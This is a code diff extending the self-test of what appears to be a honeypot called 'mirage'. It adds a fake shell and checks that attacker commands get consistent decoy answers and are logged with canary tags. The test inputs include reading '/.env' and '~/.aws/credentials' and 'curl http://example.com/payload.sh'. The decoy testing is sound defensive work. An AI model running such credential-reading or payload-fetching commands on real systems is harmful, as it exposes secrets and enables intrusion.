@@ -11,6 +11,7 @@ import gzip
 import hashlib
 import json
 import sys
+import tempfile
 from pathlib import Path
 
 from mirage.app import build_app
@@ -33,9 +34,20 @@ def run(root: Path | None = None) -> list[str]:
             raise AssertionError(f"{name}: {detail}")
         checks.append(name)
 
-    base = root or Path.cwd() / "var" / "selfplay"
+    owned: tempfile.TemporaryDirectory[str] | None = None
     if root is None:
-        base.mkdir(parents=True, exist_ok=True)
+        owned = tempfile.TemporaryDirectory(prefix="mirage-selfplay-")
+        base = Path(owned.name)
+    else:
+        base = root
+    try:
+        return _run(base, check, checks)
+    finally:
+        if owned is not None:
+            owned.cleanup()
+
+
+def _run(base: Path, check, checks: list[str]) -> list[str]:
     config = Config(
         host="127.0.0.1",
         port=0,
@@ -187,7 +199,7 @@ def run(root: Path | None = None) -> list[str]:
             users = json.loads(users_body)
             emails = {row["email"] for row in users["data"]}
             check("users-and-dump-share-email", any(email in sql for email in emails), str(emails))
-            check("users-domain", all(email.endswith("@canary.invalid") for email in emails))
+            check("users-domain", all(email.endswith(".canary.invalid") and "@mail-" in email for email in emails))
             sample = users["data"][0]
             from mirage.canaries import TEST_BIN, is_valid_thai_id, luhn_ok
 
@@ -240,6 +252,37 @@ def run(root: Path | None = None) -> list[str]:
             _, _, health = _request(host, port, "GET", "/health", headers=headers)
             check("health-after", b"mlops-gateway" in health)
 
+            from mirage.shell import Shell
+            from mirage.shellfront import running_shell
+
+            shell = Shell(engine, SESSION)
+            env_result = shell.run("cat /.env")
+            check("shell-env-status", env_result.exit_code == 0)
+            check("shell-env-matches", env_result.output == env_body)
+            check("shell-env-repeat", shell.run("cat /.env").output == env_body)
+            check("shell-aws-matches", shell.run("cat ~/.aws/credentials").output == aws_body)
+            check("shell-backup-matches", shell.run("ls -l /backup/").output == listing)
+            curled = shell.run(f"curl -s http://127.0.0.1:{port}/health")
+            check("shell-curl-local", curled.exit_code == 0 and curled.output == health)
+            external = shell.run("curl http://example.com/payload.sh")
+            external_again = shell.run("curl http://example.com/payload.sh")
+            check(
+                "shell-curl-captured",
+                external.exit_code == 0
+                and external.output == external_again.output
+                and b"example.com" in external.output,
+            )
+            check("shell-whoami", shell.run("whoami").output == b"mlops\n")
+            check("shell-pwd", shell.run("pwd").output == b"/home/mlops\n")
+            check("shell-cd", shell.run("cd /backup").exit_code == 0 and shell.run("pwd").output == b"/backup\n")
+            check("shell-find", b"/.env" in shell.run("find / -name .env").output)
+
+            with running_shell(engine, "127.0.0.1", 0) as shell_server:
+                bound_host, bound_port = shell_server.getsockname()[:2]
+                check("shell-bind-loopback", bound_host == "127.0.0.1", str(shell_server.getsockname()))
+                tcp_out = _shell_tcp(bound_host, int(bound_port), SESSION, "cat /.env")
+                check("shell-tcp-env", env_body in tcp_out, tcp_out[:120].decode("utf-8", "replace"))
+
             foreign = "sk-proj-" + ("a" * 40)
             _request(
                 host,
@@ -260,6 +303,12 @@ def run(root: Path | None = None) -> list[str]:
     http_events = [event for event in events if event.get("event") == "http.response"]
     check("tagged-before", any(event.get("canary_state") == "before_notice" for event in http_events))
     check("tagged-after", any(event.get("path") == "/health" and event.get("canary_state") == "after_notice" for event in http_events))
+    commands = [event for event in events if event.get("event") == "shell.command"]
+    check("shell-logged", any(event.get("session_id") == SESSION and event.get("command") == "cat /.env" for event in commands))
+    check(
+        "shell-canary-tag",
+        any(event.get("canary_state") in {"before_notice", "after_notice"} for event in commands),
+    )
     prompts = [event for event in events if event.get("event") == "inference.complete"]
     check("prompt-logged", any("MLOps router" in json.dumps(event.get("system_prompt")) for event in prompts))
     check("tools-logged", any("list_models" in json.dumps(event.get("tool_schemas")) for event in prompts))
@@ -306,6 +355,34 @@ def run(root: Path | None = None) -> list[str]:
         again.ledger.close()
     check("cross-process-env", cached == fresh_body, "ledgers diverged")
     return checks
+
+
+def _shell_tcp(host: str, port: int, session: str, command: str) -> bytes:
+    import socket
+
+    sock = socket.create_connection((host, port), timeout=5)
+    try:
+        sock.settimeout(5)
+        _read_prompt(sock)
+        sock.sendall(f"session {session}\n".encode())
+        _read_prompt(sock)
+        sock.sendall((command + "\n").encode())
+        return _read_prompt(sock)
+    finally:
+        sock.close()
+
+
+def _read_prompt(sock) -> bytes:
+    data = b""
+    while not data.endswith(b"$ "):
+        chunk = sock.recv(65536)
+        if not chunk:
+            break
+        data += chunk
+    marker = data.rfind(b"mlops@gateway:")
+    if marker < 0:
+        return data
+    return data[:marker]
 
 
 def _field(body: bytes, name: str) -> str:
